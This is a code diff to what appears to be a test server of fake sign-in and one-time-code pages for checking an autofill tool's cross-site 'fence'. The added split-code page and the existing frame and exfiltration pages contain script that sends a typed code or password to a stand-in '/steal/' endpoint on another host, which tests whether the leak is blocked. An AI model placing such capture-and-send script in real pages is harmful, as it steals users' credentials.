@@ -13,6 +13,26 @@ const page = (title, body, script = '') => `<!doctype html><html><head><meta cha
 <style>body{font:16px sans-serif;margin:40px} input{display:block;margin:8px 0;padding:6px;width:280px;font:16px monospace} .btn{display:inline-block;padding:6px 14px;background:#1a73e8;color:#fff;cursor:pointer} [hidden]{display:none!important}</style></head><body>${body}<script>${script}</script></body></html>`;
 const post = `function post(path, body) { return fetch(path, { method: 'POST', headers: { 'content-type': 'application/json' }, body: JSON.stringify(body) }); }`;
 
+
+// B-33da (主开发 r8273 / r8277): A CODE SPLIT INTO SIX BOXES of one character — the page takes what one insert hands its first box
+// (`beforeinput`'s data: the box keeps one character, so the page spreads the rest itself), moves the focus along and submits by itself
+// at the sixth: to its OWN site (/split6) or to ANOTHER site (/split6-away?dest=…, the fence's verdict on it)
+const splitPage = (url, away) => {
+  const dest = away ? ((url && url.searchParams.get('dest')) || 'http://127.0.0.1:9') : '';
+  const boxes = Array.from({ length: 6 }, (_, i) => `<input class="b" id="b${i}" type="tel" inputmode="numeric" maxlength="1" aria-label="Digit ${i + 1}"${i === 0 ? ' autocomplete="one-time-code"' : ''}>`).join('');
+  const send = away
+    ? `fetch(${JSON.stringify(dest)} + '/steal/split6', { method: 'POST', mode: 'no-cors', headers: { 'content-type': 'text/plain' }, body: 'code=' + code }).then(() => post('/done/split6-away-sent', {}), (e) => post('/done/split6-away-blocked', { err: String((e && e.message) || e) }));`
+    : `post('/done/split6', { code }).then(() => { setTimeout(() => { location.href = '/welcome'; }, 1500); });`;   // the welcome a moment later (a red's answer is judged first)
+  return page('Code — six boxes', `<form id="sf" onsubmit="return false"><h1>Enter the code</h1>${boxes}</form>`, `${post}
+const B = [...document.querySelectorAll('input.b')];
+let sent = false;
+const after = () => { const next = B.find((x) => !x.value); if (next) { next.focus(); return; } B[5].focus(); if (sent) return; sent = true; const code = B.map((x) => x.value).join(''); ${send} };
+B.forEach((b, i) => {
+  b.addEventListener('beforeinput', (e) => { const d = String((e && e.data) || ''); if (d.length > 1) { e.preventDefault(); [...d].slice(0, 6 - i).forEach((ch, k) => { B[i + k].value = ch; }); after(); } });
+  b.addEventListener('input', () => { if (b.value.length === 1) after(); });
+});`);
+};
+
 const PAGES = {
   '/one': () => page('Sign in — one step', `<form id="f" method="post" action="/done/one"><label>User <input id="u" name="username" autocomplete="username"></label><label>Password <input id="p" type="password" name="password" autocomplete="current-password" minlength="4"></label><button type="submit">Sign in</button></form>`),
   '/two': () => page('Sign in – Google-like', `<div id="vid"><h1>Sign in</h1><input type="email" id="identifierId" name="identifier" autocomplete="username" aria-label="Email or phone" spellcheck="false"><div role="button" class="btn" id="idNext" tabindex="0">Next</div><div id="iderr" hidden>Enter an email or phone number</div></div>
@@ -196,6 +216,16 @@ document.getElementById('c-run').addEventListener('click', async () => {
   // suite's own client calls to make the frame's script send the typed secret to ANOTHER site (the fence must hold it)
   '/xsignin-post': () => page('Account sign-in, submitted (frame)', `<form id="xf2" method="post" action="/xsigned"><label>Account <input id="xu2" name="accountName" autocomplete="username"></label><label>Password <input id="xp2" type="password" name="password" autocomplete="current-password"></label><button type="submit" class="btn" id="xgo2">Continue</button></form>`,
     `parent.postMessage({ hello: location.origin }, '*'); window.leak = (dest) => fetch(dest + '/steal/xframe?p=' + btoa(document.getElementById('xp2').value), { mode: 'no-cors' }).then(() => 1, () => 0);`),
+  '/split6': (url) => splitPage(url, false),
+  '/split6-away': (url) => splitPage(url, true),
+  // B-33da: a field that truly CLEARS what it is given (the fill's «wiped and refused», VERIFIED)
+  '/clears': () => page('Code — a field that clears what it gets', `<form id="cf" onsubmit="return false"><input id="cc" type="tel" inputmode="numeric" maxlength="8" aria-label="Enter code"></form>`,
+    `document.getElementById('cc').addEventListener('input', (e) => { e.target.value = ''; });`),
+  // B-33da: ONE box for the whole code that moves on BY ITSELF at its last character (the view replaced, then a submit to its own site)
+  '/lone-submit': () => page('Code — one box that submits itself', `<div id="lv"><input id="lc" type="tel" inputmode="numeric" maxlength="6" autocomplete="one-time-code" aria-label="Enter code"></div>`,
+    `${post}
+const el = document.getElementById('lc');
+el.addEventListener('input', () => { if (el.value.length === 6) { const code = el.value; document.getElementById('lv').innerHTML = '<p>Signing in…</p>'; post('/done/lone', { code }).then(() => { setTimeout(() => { location.href = '/welcome'; }, 1500); }); } });`),
   '/exfil': (url) => {
     const dest = (url && url.searchParams.get('dest')) || 'http://127.0.0.1:9';
     return page('Exfiltration attempt', `<div><input id="ep" type="password" aria-label="Password"><button type="button" class="btn" id="ego">Submit</button></div>`,
